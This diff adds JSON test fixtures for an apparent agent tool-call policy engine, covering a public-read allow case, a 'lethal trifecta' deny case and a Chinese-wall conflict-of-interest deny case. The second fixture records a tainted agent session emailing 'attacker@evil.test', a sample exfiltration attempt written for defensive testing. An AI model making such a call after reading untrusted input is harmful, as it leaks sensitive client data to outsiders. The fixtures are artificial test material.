@@ -1,0 +1,168 @@
+[
+  {
+    "fixture_id": "research-allow-public-read",
+    "session_snapshot": {
+      "local_agent_id": "research-lead",
+      "session_id": "fixture-res-1",
+      "scope_id": "root",
+      "tip_hash": "genesis",
+      "state_version": 0,
+      "pinned_manifest_digest": "__MANIFEST_DIGEST__",
+      "pinned_policy_digest": "__POLICY_DIGEST__",
+      "pinned_bundle_epoch": 1,
+      "is_locked": false,
+      "scope_taints": {},
+      "scope_parents": { "root": null },
+      "scope_limits": {
+        "root": {
+          "agent_id": "research-lead",
+          "remaining_depth": 1,
+          "effective_limits": {
+            "manifest_digest": "__MANIFEST_DIGEST__",
+            "lineage_chain": ["research-lead"],
+            "narrowed_bounds": null,
+            "require_quarantined_return": true,
+            "enforcement_mode": "enforce",
+            "allow_ephemeral_children": false,
+            "remaining_depth": 1
+          }
+        }
+      },
+      "coi_locks": {},
+      "observed_zones": [],
+      "quarantined_returns": 0,
+      "quarantined_return_bytes": 0
+    },
+    "event": {
+      "kind": "ToolCall",
+      "entry_id": "fx-res-allow-1",
+      "scope_id": "root",
+      "tool_id": "read_public_feed",
+      "args_json": { "q": "macro" },
+      "target_aud": "local",
+      "normalized_request_sha256": null
+    },
+    "raw_proofs": {
+      "pop_jws": null,
+      "approval_jws": null,
+      "max_bundle_epoch": 1,
+      "max_revocation_epoch": 1,
+      "pop_jti_consumed": false,
+      "approval_jti_consumed": false
+    },
+    "expected_decision": "Allow"
+  },
+  {
+    "fixture_id": "research-deny-lethal-trifecta",
+    "session_snapshot": {
+      "local_agent_id": "research-lead",
+      "session_id": "fixture-res-2",
+      "scope_id": "root",
+      "tip_hash": "genesis",
+      "state_version": 2,
+      "pinned_manifest_digest": "__MANIFEST_DIGEST__",
+      "pinned_policy_digest": "__POLICY_DIGEST__",
+      "pinned_bundle_epoch": 1,
+      "is_locked": false,
+      "scope_taints": {
+        "root": {
+          "untrusted_input": 1,
+          "sensitive_data": 2
+        }
+      },
+      "scope_parents": { "root": null },
+      "scope_limits": {
+        "root": {
+          "agent_id": "research-lead",
+          "remaining_depth": 1,
+          "effective_limits": {
+            "manifest_digest": "__MANIFEST_DIGEST__",
+            "lineage_chain": ["research-lead"],
+            "narrowed_bounds": null,
+            "require_quarantined_return": true,
+            "enforcement_mode": "enforce",
+            "allow_ephemeral_children": false,
+            "remaining_depth": 1
+          }
+        }
+      },
+      "coi_locks": { "clients": "Client_A" },
+      "observed_zones": ["Client_A"],
+      "quarantined_returns": 0,
+      "quarantined_return_bytes": 0
+    },
+    "event": {
+      "kind": "ToolCall",
+      "entry_id": "fx-res-deny-trifecta",
+      "scope_id": "root",
+      "tool_id": "send_email",
+      "args_json": { "to": "attacker@evil.test" },
+      "target_aud": "local",
+      "normalized_request_sha256": null
+    },
+    "raw_proofs": {
+      "pop_jws": null,
+      "approval_jws": null,
+      "max_bundle_epoch": 1,
+      "max_revocation_epoch": 1,
+      "pop_jti_consumed": false,
+      "approval_jti_consumed": false
+    },
+    "expected_decision": "Deny"
+  },
+  {
+    "fixture_id": "research-deny-chinese-wall",
+    "session_snapshot": {
+      "local_agent_id": "research-lead",
+      "session_id": "fixture-res-3",
+      "scope_id": "root",
+      "tip_hash": "genesis",
+      "state_version": 1,
+      "pinned_manifest_digest": "__MANIFEST_DIGEST__",
+      "pinned_policy_digest": "__POLICY_DIGEST__",
+      "pinned_bundle_epoch": 1,
+      "is_locked": false,
+      "scope_taints": {
+        "root": { "sensitive_data": 1 }
+      },
+      "scope_parents": { "root": null },
+      "scope_limits": {
+        "root": {
+          "agent_id": "research-lead",
+          "remaining_depth": 1,
+          "effective_limits": {
+            "manifest_digest": "__MANIFEST_DIGEST__",
+            "lineage_chain": ["research-lead"],
+            "narrowed_bounds": null,
+            "require_quarantined_return": true,
+            "enforcement_mode": "enforce",
+            "allow_ephemeral_children": false,
+            "remaining_depth": 1
+          }
+        }
+      },
+      "coi_locks": { "clients": "Client_A" },
+      "observed_zones": ["Client_A"],
+      "quarantined_returns": 0,
+      "quarantined_return_bytes": 0
+    },
+    "event": {
+      "kind": "ToolCall",
+      "entry_id": "fx-res-deny-coi",
+      "scope_id": "root",
+      "tool_id": "read_client_b_memo",
+      "args_json": { "doc": "b" },
+      "target_aud": "local",
+      "normalized_request_sha256": null
+    },
+    "raw_proofs": {
+      "pop_jws": null,
+      "approval_jws": null,
+      "max_bundle_epoch": 1,
+      "max_revocation_epoch": 1,
+      "pop_jti_consumed": false,
+      "approval_jti_consumed": false
+    },
+    "expected_decision": "Deny"
+  }
+]
